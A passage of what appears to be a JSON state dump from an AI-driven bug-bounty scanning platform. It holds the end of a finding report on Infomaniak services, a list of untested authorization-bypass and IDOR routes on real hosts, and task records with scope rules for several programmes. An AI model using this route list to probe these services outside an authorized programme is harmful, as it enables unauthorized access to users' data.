embedded in operator-visible URLs such as /hall?order=, /user/print-invoice?order=, /cashless/{uuid}, /success/{uuid}), which I could not demonstrate.\n\n**Counterevidence**:\n\nThe booking reference is a v4 UUID (122-bit) and numeric/internal ids are rejected (/user/order {uuid:\"78395648\"} -\u003e \"no order found\"), so it is NOT enumerable — I could not guess or enumerate a third party\u0027s booking. I searched for a leak of another order uuid (home/any-renew?bar_code, ticket barcode lookups, public catalog endpoints) and found none; no public endpoint returns other orders\u0027 uuids. No real third-party account/order data was available (hint 241: identities=[]), so the \u0027victim\u0027 booking was one I created in a separate anonymous session. Also, the sibling endpoint /user/print-invoice DOES require an additional secret (h=horder), so part of the design treats `order` as insufficient.\n\n## Coverage gaps\n\n- **Completeness**: in_progress. Incomplete scan (in_progress): the absence of a finding does not mean the target is clean; unexamined classes and open gaps were not covered.\n- Ledger entries: 112, open gaps: 20\n- unrecorded_risk_class auth bypass\n- needs_follow_up api.infomaniak.com version-prefix drift (undocumented versions 0/4/5/v0 still served; invoicing v2 lacks auth on GET while others require it) api_version_drift\n- needs_follow_up etickets.infomaniak.com/shop/BBKPS5BJP6 e-mail-code login endpoints (/user/send-login-code, /user/check-login-code, /home/send-abo-login-code, /home/check-abo-login-code, /user/check-mail) authentication_bypass\n- needs_follow_up https://calendar.infomaniak.com/public/calendar/stop-snooze/{alarm_uuid} (POST, unauthenticated) bfla\n- needs_follow_up https://sync.infomaniak.com SabreDAV principal/calendar/addressbook object-level authorization bola\n- needs_follow_up api.infomaniak.com — BOLA/IDOR on newly-confirmed write-advertising routes (/1/devices, /1/devices/{id}, /1/profile, /1/invoicing, /v0/mail/{id}) idor\n- needs_follow_up api.infomaniak.com (/1,/2: accounts, profile, drive, mail, calendar, contacts) and manager.infomaniak.com/v3/* object endpoints idor\n- needs_follow_up api.infomaniak.com ID-addressed object routes (profile/accounts/drive/mail/ksuite/devices/invoicing, all version tokens) idor\n- needs_follow_up chk.infomaniak.com URL-shortener object model: POST /create, PUT /api/1/url-shortener/{code}, PUT \u0026 DELETE /url-shortener/{code}, GET /{shortUrl} idor\n- needs_follow_up euria.infomaniak.com/api/1/shares/{shareId} and /files/{fileId} (public share read) idor\n- needs_follow_up https://shop.infomaniak.com/api/order/cart/{uuid} authenticated/account-owned cart authorization idor\n- needs_follow_up https://sync.infomaniak.com CalDAV/CardDAV cross-principal calendar/addressbook collection \u0026 .ics/.vcf object access idor\n- needs_follow_up kdrive.infomaniak.com + api.kdrive.infomaniak.com share-link data API (/{ver}/app/{drive_id}/share/{share_id}/{init,auth,files/...}) idor\n- needs_follow_up welcome.infomaniak.com /api/web-components/1/invitations/{type}/{key} (GET detail + POST accept/reject) idor\n- needs_follow_up welcome.infomaniak.com/api/components/meet/conference/{name} and /conference/code/{code} idor\n- needs_follow_up www.swisstransfer.com + swisstransfer.infomaniak.com /api/1/transfers and /accounts/{account}/transfers and /transfers/{transfer} manage routes idor\n- needs_follow_up https://login.infomaniak.com/authorize (state + PKCE enforcement at consent) oauth-state-missing\n- needs_follow_up https://login.infomaniak.com/en/oauth-success?r=\u003cjwt|url\u003e (client-side redirect) open-redirect\n- needs_follow_up api.infomaniak.com — mass-assignment (role/admin/account_id/user_id/owner/quota/plan/is_admin) on reachable write routes proto\n- needs_follow_up manager.infomaniak.com/v3/* (org/user/role/billing management, /proxy) — server-side role checks with a low-privileged session vertical_privesc\n\n"
+               },
+    "allTasks":  {
+                     "active":  "14",
+                     "tasks":  [
+                                   {
+                                       "id":  "14",
+                                       "exploration_id":  14,
+                                       "name":  "Nexus: infomaniak.com (auth-bola)",
+                                       "pinned":  false,
+                                       "description":  "Scan ID: scan_mwx3679a_ddfdb5\nProgram: Infomaniak Bug Bounty program (yeswehack)\nCoverage: 38 detector(s) Â· 38 attempt(s) Â· 0 proven Â· 24 no-signal Â· 0 inconclusive Â· 0 filtered Â· 0 throttled Â· 14 untested Â· 0 candidate(s) Â· 0 confirmed\nUntested gaps (14): api-version-drift, bfla-method-version, cve-inventory, cve-sweep, deserialization-detect, exposed-files, family-cmdi, family-deser, family-lfi, family-sqli, family-ssrf, family-ssti\nProgram rules: Prioritize IDOR / broken object-level authorization, horizontal \u0026 vertical privilege escalation, and authentication bypass on the named in-scope hosts (especially login.infomaniak.com, manager.infomaniak.com, api.infomaniak.com, kdrive/ksuite). Every candidate must be reproduced live with a working PoC demonstrating real impact on other users or private data; report only qualifying classes, and stop at the exact-host allowlist boundary. | STRICT OUT OF SCOPE: ov-xx.infomaniak.ch, od-xx.infomaniak.ch, drive.infomaniak.com, *.ftp.infomaniak.com, *.vps.infomaniak.com, *.myd.infomaniak.com, *.jcloud.ik-server.com, *.jpc.infomaniak.com, *.jpe.infomaniak.com, s3.pub, *.dbaas.infomaniak.cloud, acronis.infomaniak.com",
+                                       "goal":  "You are investigating authorized target infomaniak.com using Nexus scan scan_mwx3679a_ddfdb5.\n1. First call nexus_target_profile({\"scanId\":\"scan_mwx3679a_ddfdb5\"}) and obey all scope boundaries strictly.\n2. Call nexus_scan_coverage({\"scanId\":\"scan_mwx3679a_ddfdb5\"}) and nexus_scan_surface({\"scanId\":\"scan_mwx3679a_ddfdb5\"}).\n3. Focus on authorization boundaries, cross-account IDOR/BOLA, JWT/OAuth edge cases, and privilege escalation across the discovered endpoints.\n4. Before reporting any finding on an endpoint Nexus already saw, call nexus_scan_candidates({\"scanId\":\"scan_mwx3679a_ddfdb5\"}) and nexus_reconstruct({\"findingId\":\u003cid\u003e}). Never quote a refuted Nexus finding as confirmed unless you capture fresh contradictory baseline/test/control traffic.\n5. Program rules \u0026 strict exclusions: Prioritize IDOR / broken object-level authorization, horizontal \u0026 vertical privilege escalation, and authentication bypass on the named in-scope hosts (especially login.infomaniak.com, manager.infomaniak.com, api.infomaniak.com, kdrive/ksuite). Every candidate must be reproduced live with a working PoC demonstrating real impact on other users or private data; report only qualifying classes, and stop at the exact-host allowlist boundary. | STRICT OUT OF SCOPE: ov-xx.infomaniak.ch, od-xx.infomaniak.ch, drive.infomaniak.com, *.ftp.infomaniak.com, *.vps.infomaniak.com, *.myd.infomaniak.com, *.jcloud.ik-server.com, *.jpc.infomaniak.com, *.jpe.infomaniak.com, s3.pub, *.dbaas.infomaniak.cloud, acronis.infomaniak.com",
+                                       "status":  "running",
+                                       "created_at":  "2026-11-26T12:27:02+07:00",
+                                       "created_unix":  1795670822,
+                                       "completed_at":  "",
+                                       "completed_unix":  0,
+                                       "last_activity_unix":  1795686711,
+                                       "paused":  false,
+                                       "queued":  false,
+                                       "tokens":  {
+                                                      "input_tokens":  99550002,
+                                                      "output_tokens":  1546564,
+                                                      "cache_read_tokens":  90547840,
+                                                      "cache_write_tokens":  0
+                                                  },
+                                       "goals_total":  3,
+                                       "goals_met":  0,
+                                       "in_flight":  2,
+                                       "findings":  {
+                                                        "critical":  0,
+                                                        "high":  0,
+                                                        "medium":  2,
+                                                        "low":  0
+                                                    },
+                                       "llm_profile_id":  14,
+                                       "llm_profile_ids":  [
+                                                               14,
+                                                               11
+                                                           ],
+                                       "active_llm_profile_id":  14,
+                                       "llm_rotate":  false,
+                                       "llm_failover_state":  "ready",
+                                       "source_task_ids":  [
+
+                                                           ],
+                                       "company_ids":  null,
+                                       "coverage_enabled":  true,
+                                       "plan_quiet_mode":  true,
+                                       "target_gate":  false
+                                   },
+                                   {
+                                       "id":  "13",
+                                       "exploration_id":  13,
+                                       "name":  "Nexus: infomaniak.com (auth-bola)",
+                                       "pinned":  false,
+                                       "description":  "Scan ID: scan_mwx3679a_ddfdb5\nProgram: Infomaniak Bug Bounty program (yeswehack)\nCoverage: 38 detector(s) Â· 38 attempt(s) Â· 0 proven Â· 24 no-signal Â· 0 inconclusive Â· 0 filtered Â· 0 throttled Â· 14 untested Â· 0 candidate(s) Â· 0 confirmed\nUntested gaps (14): api-version-drift, bfla-method-version, cve-inventory, cve-sweep, deserialization-detect, exposed-files, family-cmdi, family-deser, family-lfi, family-sqli, family-ssrf, family-ssti\nProgram rules: Prioritize IDOR / broken object-level authorization, horizontal \u0026 vertical privilege escalation, and authentication bypass on the named in-scope hosts (especially login.infomaniak.com, manager.infomaniak.com, api.infomaniak.com, kdrive/ksuite). Every candidate must be reproduced live with a working PoC demonstrating real impact on other users or private data; report only qualifying classes, and stop at the exact-host allowlist boundary. | STRICT OUT OF SCOPE: ov-xx.infomaniak.ch, od-xx.infomaniak.ch, drive.infomaniak.com, *.ftp.infomaniak.com, *.vps.infomaniak.com, *.myd.infomaniak.com, *.jcloud.ik-server.com, *.jpc.infomaniak.com, *.jpe.infomaniak.com, s3.pub, *.dbaas.infomaniak.cloud, acronis.infomaniak.com",
+                                       "goal":  "You are investigating authorized target infomaniak.com using Nexus scan scan_mwx3679a_ddfdb5.\n1. First call nexus_target_profile({\"scanId\":\"scan_mwx3679a_ddfdb5\"}) and obey all scope boundaries strictly.\n2. Call nexus_scan_coverage({\"scanId\":\"scan_mwx3679a_ddfdb5\"}) and nexus_scan_surface({\"scanId\":\"scan_mwx3679a_ddfdb5\"}).\n3. Focus on authorization boundaries, cross-account IDOR/BOLA, JWT/OAuth edge cases, and privilege escalation across the discovered endpoints.\n4. Before reporting any finding on an endpoint Nexus already saw, call nexus_scan_candidates({\"scanId\":\"scan_mwx3679a_ddfdb5\"}) and nexus_reconstruct({\"findingId\":\u003cid\u003e}). Never quote a refuted Nexus finding as confirmed unless you capture fresh contradictory baseline/test/control traffic.\n5. Program rules \u0026 strict exclusions: Prioritize IDOR / broken object-level authorization, horizontal \u0026 vertical privilege escalation, and authentication bypass on the named in-scope hosts (especially login.infomaniak.com, manager.infomaniak.com, api.infomaniak.com, kdrive/ksuite). Every candidate must be reproduced live with a working PoC demonstrating real impact on other users or private data; report only qualifying classes, and stop at the exact-host allowlist boundary. | STRICT OUT OF SCOPE: ov-xx.infomaniak.ch, od-xx.infomaniak.ch, drive.infomaniak.com, *.ftp.infomaniak.com, *.vps.infomaniak.com, *.myd.infomaniak.com, *.jcloud.ik-server.com, *.jpc.infomaniak.com, *.jpe.infomaniak.com, s3.pub, *.dbaas.infomaniak.cloud, acronis.infomaniak.com",
+                                       "status":  "timeout",
+                                       "created_at":  "2026-11-26T12:26:56+07:00",
+                                       "created_unix":  1795670816,
+                                       "completed_at":  "2026-11-26T14:27:50+07:00",
+                                       "completed_unix":  1795678070,
+                                       "last_activity_unix":  1795678070,
+                                       "paused":  false,
+                                       "queued":  false,
+                                       "tokens":  {
+                                                      "input_tokens":  65389768,
+                                                      "output_tokens":  953260,
+                                                      "cache_read_tokens":  60190080,
+                                                      "cache_write_tokens":  0
+                                                  },
+                                       "goals_total":  4,
+                                       "goals_met":  0,
+                                       "in_flight":  0,
+                                       "findings":  {
+                                                        "critical":  0,
+                                                        "high":  0,
+                                                        "medium":  0,
+                                                        "low":  0
+                                                    },
+                                       "llm_profile_id":  14,
+                                       "llm_profile_ids":  [
+                                                               14,
+                                                               11
+                                                           ],
+                                       "active_llm_profile_id":  14,
+                                       "llm_rotate":  false,
+                                       "llm_failover_state":  "ready",
+                                       "source_task_ids":  [
+
+                                                           ],
+                                       "company_ids":  null,
+                                       "coverage_enabled":  true,
+                                       "plan_quiet_mode":  true,
+                                       "target_gate":  false
+                                   },
+                                   {
+                                       "id":  "12",
+                                       "exploration_id":  12,
+                                       "name":  "Nexus: m.dana.id (auth-bola)",
+                                       "pinned":  false,
+                                       "description":  "Scan ID: scan_mwvqpz1a_3dbfcd\nProgram: DANA Bug Bounty Program (yeswehack)\nCoverage: 44 detector(s) Â· 44 attempt(s) Â· 0 proven Â· 26 no-signal Â· 1 inconclusive Â· 0 filtered Â· 0 throttled Â· 17 untested Â· 0 candidate(s) Â· 0 confirmed\nUntested gaps (17): api-version-drift, basket-idor, bfla-method-version, cve-inventory, cve-sweep, default-creds, exposed-files, family-cmdi, family-deser, family-lfi, family-sqli, family-ssrf\nProgram rules: Program: DANA Bug Bounty Program (YesWeHack). PRIORITIZE high-value qualifying classes: account takeover (ATO) incl. using another user\u0027s funds, IDOR/horizontal \u0026 vertical privilege escalation, auth bypass/broken authentication, mass sensitive-data exposure (identity, balance, account, transaction records), and business-logic abuse with real impact. STRICTLY OUT OF SCOPE HOSTS (NEVER TOUCH): webdev.dana.id, wp.dana.id, fiat.dana.id, cmsdev.dana.id, techops.dana.id, dm.dana.id, encrypt.dana.id. EXACT-HOST-ONLY: *.dana.id is out of scope except m.dana.id and mgs-gw.dana.id; no other subdomains, no non-production environments. XSS/CORS/CSRF only count with demonstrated real security impact on another user\u0027s account or data. No DoS, no high-traffic scanners, stay \u003c=10 req/s, test only own accounts. Do not report excluded/known classes.",
+                                       "goal":  "You are investigating authorized target m.dana.id using Nexus scan scan_mwvqpz1a_3dbfcd.\n1. First call nexus_target_profile({\"scanId\":\"scan_mwvqpz1a_3dbfcd\"}) and obey all scope boundaries strictly.\n2. Call nexus_scan_coverage({\"scanId\":\"scan_mwvqpz1a_3dbfcd\"}) and nexus_scan_surface({\"scanId\":\"scan_mwvqpz1a_3dbfcd\"}).\n3. Focus on authorization boundaries, cross-account IDOR/BOLA, JWT/OAuth edge cases, and privilege escalation across the discovered endpoints.\n4. Before reporting any finding on an endpoint Nexus already saw, call nexus_scan_candidates({\"scanId\":\"scan_mwvqpz1a_3dbfcd\"}) and nexus_reconstruct({\"findingId\":\u003cid\u003e}). Never quote a refuted Nexus finding as confirmed unless you capture fresh contradictory baseline/test/control traffic.\n5. Program rules \u0026 strict exclusions: Program: DANA Bug Bounty Program (YesWeHack). PRIORITIZE high-value qualifying classes: account takeover (ATO) incl. using another user\u0027s funds, IDOR/horizontal \u0026 vertical privilege escalation, auth bypass/broken authentication, mass sensitive-data exposure (identity, balance, account, transaction records), and business-logic abuse with real impact. STRICTLY OUT OF SCOPE HOSTS (NEVER TOUCH): webdev.dana.id, wp.dana.id, fiat.dana.id, cmsdev.dana.id, techops.dana.id, dm.dana.id, encrypt.dana.id. EXACT-HOST-ONLY: *.dana.id is out of scope except m.dana.id and mgs-gw.dana.id; no other subdomains, no non-production environments. XSS/CORS/CSRF only count with demonstrated real security impact on another user\u0027s account or data. No DoS, no high-traffic scanners, stay \u003c=10 req/s, test only own accounts. Do not report excluded/known classes.",
+                                       "status":  "timeout",
+                                       "created_at":  "2026-11-25T14:35:03+07:00",
+                                       "created_unix":  1795592103,
+                                       "completed_at":  "2026-11-25T16:37:12+07:00",
+                                       "completed_unix":  1795599432,
+                                       "last_activity_unix":  1795599433,
+                                       "paused":  false,
+                                       "queued":  false,
+                                       "tokens":  {
+                                                      "input_tokens":  46339959,
+                                                      "output_tokens":  751560,
+                                                      "cache_read_tokens":  44678656,
+                                                      "cache_write_tokens":  0
+                                                  },
+                                       "goals_total":  3,
+                                       "goals_met":  0,
+                                       "in_flight":  0,
+                                       "findings":  {
+                                                        "critical":  0,
+                                                        "high":  0,
+                                                        "medium":  0,
+                                                        "low":  0
+                                                    },
+                                       "llm_profile_ids":  [
+
+                                                           ],
+                                       "llm_rotate":  false,
+                                       "llm_failover_state":  "default",
+                                       "source_task_ids":  [
+
+                                                           ],
+                                       "company_ids":  null,
+                                       "coverage_enabled":  true,
+                                       "plan_quiet_mode":  true,
+                                       "target_gate":  false
+                                   },
+                                   {
+                                       "id":  "11",
+                                       "exploration_id":  11,
+                                       "name":  "Nexus: sumba-cuan.store (gaps)",
+                                       "pinned":  false,
+                                       "description":  "Scan ID: scan_mwsq08yf_982407\nCoverage: 104 detector(s) Â· 119 attempt(s) Â· 9 proven Â· 94 no-signal Â· 2 inconclusive Â· 1 filtered Â· 0 throttled Â· 13 untested Â· 9 candidate(s) Â· 2 confirmed Â· classes behind an edge/rate limit are unknown, not clean\nUntested gaps (7): bfla-method-version, cve-inventory, family-bypass_403, idor-cross-account, jwt-weak-secret, race-condition, race-single-packet",
+                                       "goal":  "You are investigating authorized target sumba-cuan.store using Nexus scan scan_mwsq08yf_982407.\n1. First call nexus_target_profile({\"scanId\":\"scan_mwsq08yf_982407\"}) and obey all scope boundaries strictly.\n2. Call nexus_scan_coverage({\"scanId\":\"scan_mwsq08yf_982407\"}) and nexus_scan_surface({\"scanId\":\"scan_mwsq08yf_982407\"}).\n3. Focus on untested and WAF-filtered detector classes from nexus_scan_coverage and endpoints from nexus_scan_surface. Do not re-run no-signal classes without new inputs.\n4. Before reporting any finding on an endpoint Nexus already saw, call nexus_scan_candidates({\"scanId\":\"scan_mwsq08yf_982407\"}) and nexus_reconstruct({\"findingId\":\u003cid\u003e}). Never quote a refuted Nexus finding as confirmed unless you capture fresh contradictory baseline/test/control traffic.",
+                                       "status":  "timeout",
+                                       "created_at":  "2026-11-25T09:07:45+07:00",
+                                       "created_unix":  1795572465,
+                                       "completed_at":  "2026-11-25T10:08:49+07:00",
+                                       "completed_unix":  1795576129,
+                                       "last_activity_unix":  1795576130,
+                                       "paused":  false,
+                                       "queued":  false,
+                                       "tokens":  {
+                                                      "input_tokens":  11813198,
+                                                      "output_tokens":  243046,
+                                                      "cache_read_tokens":  10175488,
+                                                      "cache_write_tokens":  0
+                                                  },
+                                       "goals_total":  6,
+                                       "goals_met":  0,
+                                       "in_flight":  0,
+                                       "findings":  {
+                                                        "critical":  0,
+                                                        "high":  0,
+                                                        "medium":  0,
+                                                        "low":  0
+                                                    },
+                                       "llm_profile_ids":  [
+
+                                                           ],
+                                       "llm_rotate":  false,
+                                       "llm_failover_state":  "default",
+                                       "source_task_ids":  [
+
+                                                           ],
+                                       "company_ids":  null,
+                                       "coverage_enabled":  true,
+                                       "plan_quiet_mode":  true,
+                                       "target_gate":  false
+                                   },
+                                   {
+                                       "id":  "10",
+                                       "exploration_id":  10,
+                                       "name":  "Provider smoke",
+                                       "pinned":  false,
+                                       "description":  "Chat smoke test.",
+                                       "goal":  "[targetless] Answer the operator without contacting any target.",
+                                       "status":  "done",
+                                       "created_at":  "2026-11-24T14:24:09+07:00",
+                                       "created_unix":  1795505049,
+                                       "completed_at":  "2026-11-24T14:26:09+07:00",
+                                       "completed_unix":  1795505169,
+                                       "last_activity_unix":  1795508037,
+                                       "paused":  false,
+                                       "queued":  false,
+                                       "tokens":  {
+                                                      "input_tokens":  274275,
+                                                      "output_tokens":  6592,
+                                                      "cache_read_tokens":  103253,
+                                                      "cache_write_tokens":  0
+                                                  },
+                                       "goals_total":  1,
+                                       "goals_met":  1,
+                                       "in_flight":  0,
+                                       "findings":  {
+                                                        "critical":  0,
+                                                        "high":  0,
+                                                        "medium":  0,
+                                                        "low":  0
+                                                    },
+                                       "llm_profile_ids":  [
+
+                                                           ],
+                                       "llm_rotate":  false,
+                                       "llm_failover_state":  "default",
+                                       "source_task_ids":  [
+
+                                                           ],
+                                       "company_ids":  null,
+                                       "coverage_enabled":  true,
+                                       "plan_quiet_mode":  true,
+                                       "target_gate":  false
+                                   },
+                                   {
+                                       "id":  "9",
+                                       "exploration_id":  9,
+                                       "name":  "Nexus MCP fresh free",
+                                       "pinned":  false,
+                                       "description":  "Read Nexus coverage through MCP.",
+                                       "goal":  "[targetless] Call mcp__nexus__nexus_scan_coverage with {\"scanId\":\"scan_mwswj9iz_2b453f\"} and report its headline. No other tool.",
+                                       "status":  "timeout",
+                                       "created_at":  "2026-11-24T12:58:49+07:00",
+                                       "created_unix":  1795499929,
+                                       "completed_at":  "2026-11-24T13:09:40+07:00",
+                                       "completed_unix":  1795500580,
+                                       "last_activity_unix":  1795505040,
+                                       "paused":  true,
+                                       "queued":  false,
+                                       "tokens":  {
+                                                      "input_tokens":  0,
+                                                      "output_tokens":  0,
+                                                      "cache_read_tokens":  0,
+                                                      "cache_write_tokens":  0
+                                                  },
+                                       "goals_total":  0,
+                                       "goals_met":  0,
+                                       "in_flight":  0,
+                                       "findings":  {
+                                                        "critical":  0,
+                                                        "high":  0,
+                                                        "medium":  0,
+                                                        "low":  0
+                                                    },
+                                       "llm_profile_ids":  [
+
+                                                           ],
+                                       "llm_rotate":  false,
+                                       "llm_failover_state":  "default",
+                                       "source_task_ids":  [
+
+                                                           ],
+                                       "company_ids":  null,
+                                       "coverage_enabled":  true,
+                                       "plan_quiet_mode":  true,
+                                       "target_gate":  false
+                                   },
+                                   {
+                                       "id":  "8",
+                                       "exploration_id":  8,
+                                       "name":  "Nexus MCP rotate",
+                                       "pinned":  false,
+                                       "description":  "Read Nexus coverage through MCP.",
+                                       "goal":  "[targetless] Call the MCP tool mcp__nexus__nexus_scan_coverage with arguments {\"scanId\":\"scan_mwswj9iz_2b453f\"}. Then report only the headline from the tool result. Do not add scope and do not call any other tool.",
+                                       "status":  "timeout",
+                                       "created_at":  "2026-11-24T12:57:17+07:00",
+                                       "created_unix":  1795499837,
+                                       "completed_at":  "2026-11-24T13:08:00+07:00",
+                                       "completed_unix":  1795500480,
+                                       "last_activity_unix":  1795500481,
+                                       "paused":  true,
+                                       "queued":  false,
+                                       "tokens":  {
+                                                      "input_tokens":  0,
+                                                      "output_tokens":  0,
+                                                      "cache_read_tokens":  0,
+                                                      "cache_write_tokens":  0
+                                                  },
+                                       "goals_total":  1,
+                                       "goals_met":  0,
+                                       "in_flight":  0,
+                                       "findings":  {
+                                                        "critical":  0,
+                                                        "high":  0,
+                                                        "medium":  0,
+                                                        "low":  0
+                                                    },
+                                       "llm_profile_ids":  [
+
+                                                           ],
+                                       "llm_rotate":  true,
+                                       "llm_failover_state":  "default",
+                                       "source_task_ids":  [
+
+                                                           ],
+                                       "company_ids":  null,
+                                       "coverage_enabled":  true,
+                                       "plan_quiet_mode":  true,
+                                       "target_gate":  false
+                                   },
+                                   {
+                                       "id":  "7",
+                                       "exploration_id":  7,
+                                       "name":  "Nexus MCP visible",
+                                       "pinned":  false,
+                                       "description":  "Read Nexus coverage through MCP.",
+                                       "goal":  "[targetless] Call the MCP tool mcp__nexus__nexus_scan_coverage with arguments {\"scanId\":\"scan_mwswj9iz_2b453f\"}. Then report only the headline from the tool result. Do not add scope and do not call any other tool.",
+                                       "status":  "done",
+                                       "created_at":  "2026-11-24T12:55:51+07:00",
+                                       "created_unix":  1795499751,
+                                       "completed_at":  "2026-11-24T12:57:07+07:00",
+                                       "completed_unix":  1795499827,
+                                       "last_activity_unix":  1795499827,
+                                       "paused":  false,
+                                       "queued":  false,
+                                       "tokens":  {
+                                                      "input_tokens":  0,
+                                                      "output_tokens":  0,
+                                                      "cache_read_tokens":  0,
+                                                      "cache_write_tokens":  0
+                                                  },
+                                       "goals_total":  0,
+                                       "goals_met":  0,
+                                       "in_flight":  0,
+                                       "findings":  {
+                                                        "critical":  0,
+                                                        "high":  0,
+                                                        "medium":  0,
+                                                        "low":  0
+                                                    },
+                                       "llm_profile_ids":  [
+
+                                                           ],
+                                       "llm_rotate":  false,
+                                       "llm_failover_state":  "default",
+                                       "source_task_ids":  [
+
+                                                           ],
+                                       "company_ids":  null,
+                                       "coverage_enabled":  true,
+                                       "plan_quiet_mode":  true,
+                                       "target_gate":  false
+                                   },
+                                   {
+                                       "id":  "6",
+                                       "exploration_id":  6,
+                                       "name":  "Nexus MCP beam",
+                                       "pinned":  false,
+                                       "description":  "Read Nexus coverage through MCP.",
+                                       "goal":  "[targetless] Call the MCP tool mcp__nexus__nexus_scan_coverage with arguments {\"scanId\":\"scan_mwswj9iz_2b453f\"}. Then report only the headline from the tool result. Do not add scope and do not call any other tool.",
+                                       "status":  "timeout",
+                                       "created_at":  "2026-11-24T12:53:29+07:00",
+                                       "created_unix":  1795499609,
+                                       "completed_at":  "2026-11-24T13:03:51+07:00",
+                                       "completed_unix":  1795500231,
+                                       "last_activity_unix":  1795500231,
+                                       "paused":  true,
+                                       "queued":  false,
+                                       "tokens":  {
+                                                      "input_tokens":  8123,
+                                                      "output_tokens":  533,
+                                                      "cache_read_tokens":  5248,
+                                                      "cache_write_tokens":  0
+                                                  },
+                                       "goals_total":  1,
+                                       "goals_met":  0,
+                                       "in_flight":  0,
+                                       "findings":  {
+                                                        "critical":  0,
+                                                        "high":  0,
+                                                        "medium":  0,
+                                                        "low":  0
+                                                    },
+                                       "llm_profile_ids":  [
+
+                                                           ],
+                                       "llm_rotate":  false,
+                                       "llm_failover_state":  "default",
+                                       "source_task_ids":  [
+
+                                                           ],
+                                       "company_ids":  null,
+                                       "coverage_enabled":  true,
+                                       "plan_quiet_mode":  true,
+                                       "target_gate":  false
+                                   },
+                                   {
+                                       "id":  "5",
+                                       "exploration_id":  5,
+                                       "name":  "Nexus MCP free model",
+                                       "pinned":  false,
+                                       "description":  "Read Nexus coverage through MCP.",
+                                       "goal":  "[targetless] Call the MCP tool mcp__nexus__nexus_scan_coverage with arguments {\"scanId\":\"scan_mwswj9iz_2b453f\"}. Then report only the headline from the tool result. Do not add scope and do not call any other tool.",
+                                       "status":  "done",
+                                       "created_at":  "2026-11-24T12:51:28+07:00",
+                                       "created_unix":  1795499488,
+                                       "completed_at":  "2026-11-24T12:52:49+07:00",
+                                       "completed_unix":  1795499569,
+                                       "last_activity_unix":  1795499569,
+                                       "paused":  false,
+                                       "queued":  false,
+                                       "tokens":  {
+                                                      "input_tokens":  0,
+                                                      "output_tokens":  0,
+                                                      "cache_read_tokens":  0,
+                                                      "cache_write_tokens":  0
+                                                  },
+                                       "goals_total":  0,
+                                       "goals_met":  0,
+                                       "in_flight":  0,
+                                       "findings":  {
+                                                        "critical":  0,
+                                                        "high":  0,
+                                                        "medium":  0,
+                                                        "low":  0
+                                                    },
+                                       "llm_profile_ids":  [
+
+                                                           ],
+                                       "llm_rotate":  false,
+                                       "llm_failover_state":  "default",
+                                       "source_task_ids":  [
+
+                                                           ],
+                                       "company_ids":  null,
+                                       "coverage_enabled":  true,
+                                       "plan_quiet_mode":  true,
+                                       "target_gate":  false
+                                   },
+                                   {
+                                       "id":  "4",
+                                       "exploration_id":  4,
+                                       "name":  "Nexus MCP 1k",
+                                       "pinned":  false,
+                                       "description":  "Read Nexus coverage via MCP.",
+                                       "goal":  "[targetless] Call mcp__nexus__nexus_scan_coverage with {\"scanId\":\"scan_mwswj9iz_2b453f\"}. Then answer with the headline. Do not use any other tool.",
+                                       "status":  "timeout",
+                                       "created_at":  "2026-11-24T12:24:24+07:00",
+                                       "created_unix":  1795497864,
+                                       "completed_at":  "2026-11-24T12:49:51+07:00",
+                                       "completed_unix":  1795499391,
+                                       "last_activity_unix":  1795499391,
+                                       "paused":  false,
+                                       "queued":  false,
+                                       "tokens":  {
+                                                      "input_tokens":  12816,
+                                                      "output_tokens":  79,
+                                                      "cache_read_tokens":  116,
+                                                      "cache_write_tokens":  0
+                                                  },
+                                       "goals_total":  0,
+                                       "goals_met":  0,
+                                       "in_flight":  0,
+                                       "findings":  {
+                                                        "critical":  0,
+                                                        "high":  0,
+                                                        "medium":  0,
+                                                        "low":  0
+                                                    },
+                                       "llm_profile_ids":  [
+
+                                                           ],
+                                       "llm_rotate":  false,
+                                       "llm_failover_state":  "default",
+                                       "source_task_ids":  [
+
+                                                           ],
+                                       "company_ids":  null,
+                                       "coverage_enabled":  true,
+                                       "plan_quiet_mode":  true,
+                                       "target_gate":  false
+                                   },
+                                   {
+                                       "id":  "3",
+                                       "exploration_id":  3,
+                                       "name":  "Nexus MCP call 32k",
+                                       "pinned":  false,
+                                       "description":  "One MCP read, no target traffic.",
+                                       "goal":  "[targetless] Use the MCP tool mcp__nexus__nexus_scan_coverage with arguments {\"scanId\":\"scan_mwswj9iz_2b453f\"}. Report only the headline from the result. Do not add scope, do not start a scan, do not contact any target, and do not call another tool.",
+                                       "status":  "timeout",
+                                       "created_at":  "2026-11-24T12:02:38+07:00",
+                                       "created_unix":  1795496558,
+                                       "completed_at":  "2026-11-24T12:52:10+07:00",
+                                       "completed_unix":  1795499530,
+                                       "last_activity_unix":  1795499530,
+                                       "paused":  false,
+                                       "queued":  false,
+                                       "tokens":  {
+                                                      "input_tokens":  4661,
+                                                      "output_tokens":  160,
+                                                      "cache_read_tokens":  2239,
+                                                      "cache_write_tokens":  0
+                                                  },
+                                       "goals_total":  1,
+                                       "goals_met":  0,
+                                       "in_flight":  0,
+                                       "findings":  {
+                                                        "critical":  0,
+                                                        "high":  0,
+                                                        "medium":  0,
+                                                        "low":  0
+                                                    },
+                                       "llm_profile_ids":  [
+
+                                                           ],
+                                       "llm_rotate":  false,
+                                       "llm_failover_state":  "default",
+                                       "source_task_ids":  [
+
+                                                           ],
+                                       "company_ids":  null,
+                                       "coverage_enabled":  true,
+                                       "plan_quiet_mode":  true,
+                                       "target_gate":  false
+                                   },
+                                   {
+                                       "id":  "2",
+                                       "exploration_id":  2,
+                                       "name":  "Nexus MCP call",
+                                       "pinned":  false,
+                                       "description":  "One MCP read, no target traffic.",
+                                       "goal":  "[targetless] Use the MCP tool mcp__nexus__nexus_scan_coverage with arguments {\"scanId\":\"scan_mwswj9iz_2b453f\"}. Report only the headline from its response. Do not add scope, do not start a scan, do not contact any target, and do not call another tool.",
+                                       "status":  "done",
+                                       "created_at":  "2026-11-24T11:51:04+07:00",
+                                       "created_unix":  1795495864,
+                                       "completed_at":  "2026-11-24T12:01:11+07:00",
+                                       "completed_unix":  1795496471,
+                                       "last_activity_unix":  1795496472,
+                                       "paused":  false,
+                                       "queued":  false,
+                                       "tokens":  {
+                                                      "input_tokens":  0,
+                                                      "output_tokens":  0,
+                                                      "cache_read_tokens":  0,
+                                                      "cache_write_tokens":  0
+                                                  },
+                                       "goals_total":  0,
+                                       "goals_met":  0,
+                                       "in_flight":  0,
+                                       "findings":  {
+                                                        "critical":  0,
+                                                        "high":  0,
+                                                        "medium":  0,
+                                                        "low":  0
+                                                    },
+                                       "llm_profile_ids":  [
+
+                                                           ],
+                                       "llm_rotate":  false,
+                                       "llm_failover_state":  "default",
+                                       "source_task_ids":  [
+
+                                                           ],
